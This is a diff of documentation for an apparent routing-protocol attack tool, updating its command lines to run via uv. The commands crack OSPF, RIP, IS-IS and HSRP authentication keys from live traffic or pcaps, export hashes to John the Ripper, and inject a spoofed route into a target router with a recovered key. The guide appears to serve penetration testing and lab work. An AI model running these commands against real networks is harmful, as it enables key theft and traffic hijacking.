@@ -34,7 +34,7 @@ The multicast IGPs (OSPF, RIP, IS-IS) are visible to anyone on the segment, so
 a live capture on the attack interface sees them directly:
 
 ```bash
-sudo .venv/bin/python main.py --crack --interface eth0 \
+sudo -E uv run routopsy --crack --interface eth0 \
   --wordlist /usr/share/wordlists/rockyou.txt --scan-timeout 25
 ```
 
@@ -53,7 +53,7 @@ traffic actually flows — a SPAN port, an on-path position, or (in a lab) insid
 one of the speakers — and then cracked from the pcap:
 
 ```bash
-sudo .venv/bin/python main.py --crack --pcap session.pcap \
+sudo -E uv run routopsy --crack --pcap session.pcap \
   --wordlist /usr/share/wordlists/rockyou.txt
 ```
 
@@ -63,7 +63,7 @@ When the key isn't in your wordlist, hand the work to a GPU rig. `--john <file>`
 writes each captured challenge as a John the Ripper **jumbo** hash line:
 
 ```bash
-sudo .venv/bin/python main.py --crack --pcap session.pcap --john hashes.txt
+sudo -E uv run routopsy --crack --pcap session.pcap --john hashes.txt
 ```
 
 | Protocol | John format |
@@ -85,7 +85,7 @@ john --show --format=net-md5 hashes.txt
 cracking in-tool:
 
 ```bash
-sudo .venv/bin/python main.py --crack --pcap session.pcap --john hashes.txt
+sudo -E uv run routopsy --crack --pcap session.pcap --john hashes.txt
 ```
 
 ## Using the recovered key
@@ -95,7 +95,7 @@ authenticated session:
 
 ```bash
 # e.g. an OSPF domain whose MD5 key you just recovered
-sudo .venv/bin/python main.py --interface eth0 --protocol ospf \
+sudo -E uv run routopsy --interface eth0 --protocol ospf \
   --inject 10.99.0.0/16 --target 10.10.10.1 --password ospfkey123
 ```
 
@@ -118,5 +118,5 @@ captures with known keys:
   <https://github.com/kholia/my-pcaps/tree/master/EIGRP>
 
 ```bash
-sudo .venv/bin/python main.py --crack --pcap HSRP-auth-md5-openwall.pcap --wordlist rockyou.txt
+sudo -E uv run routopsy --crack --pcap HSRP-auth-md5-openwall.pcap --wordlist rockyou.txt
 ```
